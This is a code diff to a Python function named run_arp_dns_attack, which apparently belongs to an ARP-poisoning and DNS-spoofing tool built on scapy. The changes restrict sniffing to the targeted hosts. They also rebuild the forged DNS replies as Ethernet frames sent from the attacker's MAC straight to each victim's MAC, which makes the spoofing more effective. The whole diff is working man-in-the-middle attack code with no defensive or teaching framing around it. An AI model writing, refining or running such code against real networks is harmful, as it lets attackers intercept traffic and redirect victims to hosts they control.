@@ -209,6 +209,11 @@ def run_arp_dns_attack(
     def handle(packet) -> None:
         if stop_event.is_set():
             return
+        if packet.haslayer(scapy["IP"]):
+            src_ip = str(packet[scapy["IP"]].src)
+            dst_ip = str(packet[scapy["IP"]].dst)
+            if src_ip not in target_macs and dst_ip not in target_macs:
+                return
         observation = _metadata(
             scapy,
             packet,
@@ -255,14 +260,18 @@ def run_arp_dns_attack(
                     rdata=value,
                 ),
             )
+        reply_mac = target_macs.get(str(packet[scapy["IP"]].src))
+        if not reply_mac:
+            return
         spoof = (
-            scapy["IP"](src=packet[scapy["IP"]].dst, dst=packet[scapy["IP"]].src)
+            scapy["Ether"](src=attacker_mac, dst=reply_mac)
+            / scapy["IP"](src=packet[scapy["IP"]].dst, dst=packet[scapy["IP"]].src)
             / scapy["UDP"](
                 sport=packet[scapy["UDP"]].dport, dport=packet[scapy["UDP"]].sport
             )
             / dns_layer
         )
-        scapy["send"](spoof, iface=params.iface, verbose=False)
+        scapy["sendp"](spoof, iface=params.iface, verbose=False)
 
     sniffer = scapy["AsyncSniffer"](
         iface=params.iface,
